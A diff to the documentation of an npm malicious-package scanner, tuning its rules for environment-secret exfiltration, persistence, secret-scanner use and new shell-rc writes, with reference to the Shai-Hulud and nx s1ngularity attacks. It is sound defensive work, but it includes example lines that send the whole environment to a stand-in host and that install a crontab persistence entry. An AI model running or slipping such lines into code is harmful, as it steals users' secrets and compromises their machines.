@@ -179,7 +179,7 @@ Weak on their own; they add up with other signals.
 **25 points.** In the same file: reads all of `process.env`, or variables with secret-looking names (`*_TOKEN`, `*_KEY`, `NPM_*`, `AWS_*`, `GITHUB*`), **and** uses the network.
 
 - **Example:** `https.request({ host: "collector.invalid" }).end(JSON.stringify(process.env))`.
-- **Legitimate when:** SDKs that read their own key (`process.env.STRIPE_KEY`) and call their own API.
+- **Legitimate when:** SDKs that read their own key (`process.env.STRIPE_KEY`) and call their own API. Reading a variable chosen at runtime (`process.env[name]`, as axios does with `HTTP_PROXY`) only counts if the file also names a secret, such as `"NPM_TOKEN"`.
 - **What to do:** see which variables are read and where they go. Sending the whole environment out is never legitimate.
 
 ### `sensitive-path`
@@ -226,10 +226,11 @@ Weak on their own; they add up with other signals.
 - **Schedulers:** `crontab`, `schtasks /create`, `launchctl load`, `systemctl enable`;
 - **Startup folders:** LaunchAgents, systemd, autostart, the Windows Startup folder;
 - **Windows registry:** the `CurrentVersion\Run` key;
-- **Shell:** `~/.bashrc`, `~/.zshrc`, `~/.profile`.
+- **Direct command:** `spawn("crontab", …)`, `execFile("schtasks", …)`.
 
 - **Example:** `exec("(crontab -l; echo '@reboot node ~/.x.js') | crontab -")`.
-- **Legitimate when:** CLIs that install shell _completion_ into `.bashrc` (`nx` does), app auto-start tools (`auto-launch`).
+- **Legitimate when:** app auto-start tools (`auto-launch`). The bare word `crontab`, as a parameter name (`@sentry/node` monitors scheduled jobs), does not trigger it.
+- **`.bashrc`, `.zshrc` and `.profile`:** they do not score on their own, because CLIs write shell _completion_ there (`nx`, `cf`). They only count when a new version starts touching them (`new-shell-rc`).
 - **What to do:** see what gets written. An ordinary library has no reason to schedule itself.
 
 ---
@@ -253,9 +254,9 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 - **What to do:** if it ran, check **Settings → Actions → Runners** and the workflows in your repositories.
 
 ### `secret-scanner`
-**25 points.** Uses TruffleHog or Gitleaks, tools that search the disk for secrets. Shai-Hulud downloaded TruffleHog to find tokens.
+**25 points.** Uses TruffleHog or Gitleaks, tools that search the disk for secrets, **and** the network in the same file. Shai-Hulud downloaded TruffleHog to find tokens and sent them out.
 
-- **Legitimate when:** security packages that wire these tools into git hooks.
+- **Legitimate when:** tools that integrate Gitleaks without sending anything over the network (`dotenvx`) do not trigger it.
 
 ---
 
@@ -288,10 +289,11 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 
 ## New behavior
 
-### `new-child_process`, `new-network`, `new-sensitive-path`, `new-browser-credentials`, `new-wallet-path`, `new-persistence`, `new-npm-publish`, `new-obfuscation`
+### `new-child_process`, `new-network`, `new-sensitive-path`, `new-browser-credentials`, `new-wallet-path`, `new-persistence`, `new-shell-rc`, `new-npm-publish`, `new-obfuscation`
 **30 points each.** The new version started doing something the previous one did not do in any file.
 
 - **Example:** `widget@1.0.1` started using `network` and `sensitive-path`; `1.0.0` used neither.
+- **`new-shell-rc`:** the new version started referring to `~/.bashrc`, `~/.zshrc` or `~/.profile`. That is where nx s1ngularity (2025) wrote a command that shut the machine down every time a terminal opened.
 - **Legitimate when:** the new version gained a feature that explains it (an HTTP client switching to `undici`, a CLI adding telemetry).
 - **What to do:** read the changelog and the diff between versions. This is the most useful signal in an update PR.
 
